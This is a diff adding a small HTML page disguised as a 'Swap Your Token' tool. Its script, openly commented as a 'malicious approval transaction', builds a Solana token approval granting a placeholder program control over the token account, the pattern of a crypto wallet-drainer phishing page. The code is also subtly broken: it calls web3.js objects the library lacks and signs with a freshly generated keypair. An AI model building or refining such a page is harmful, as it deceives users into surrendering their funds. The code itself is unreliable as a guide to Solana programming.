@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Swap Token</title>
+</head>
+<body>
+    <h1>Swap Your Token</h1>
+    <button id="swapButton">Swap</button>
+
+    <script src="https://cdn.jsdelivr.net/npm/@solana/web3.js@1.30.3/dist/index.iife.min.js"></script>
+    <script>
+        const swapButton = document.getElementById('swapButton');
+        swapButton.addEventListener('click', async () => {
+            const connection = new solanaWeb3.Connection(solanaWeb3.clusterApiUrl('devnet'));
+            const provider = solanaWeb3.Keypair.generate();
+            const wallet = new solanaWeb3.WalletAdapter(provider);
+
+            await wallet.connect();
+
+            // Create token account
+            const tokenMint = new solanaWeb3.PublicKey('YOUR_TOKEN_MINT_ADDRESS');
+            const tokenAccount = await solanaWeb3.Token.createTokenAccount(
+                connection, wallet.payer, tokenMint, wallet.publicKey
+            );
+
+            // Create malicious approval transaction
+            const programId = new solanaWeb3.PublicKey('YOUR_PROGRAM_ID');
+            const approveInstruction = solanaWeb3.Token.createApproveInstruction(
+                programId,
+                tokenAccount.publicKey,
+                wallet.publicKey,
+                solanaWeb3.Token.TOKEN_PROGRAM_ID,
+                [programId]
+            );
+
+            const transaction = new solanaWeb3.Transaction();
+            transaction.add(approveInstruction);
+
+            // Sign and send transaction
+            const signature = await solanaWeb3.sendAndConfirmTransaction(
+                connection,
+                transaction,
+                [wallet.payer]
+            );
+
+            console.log('Approval transaction signature:', signature);
+        });
+    </script>
+</body>
+</html>
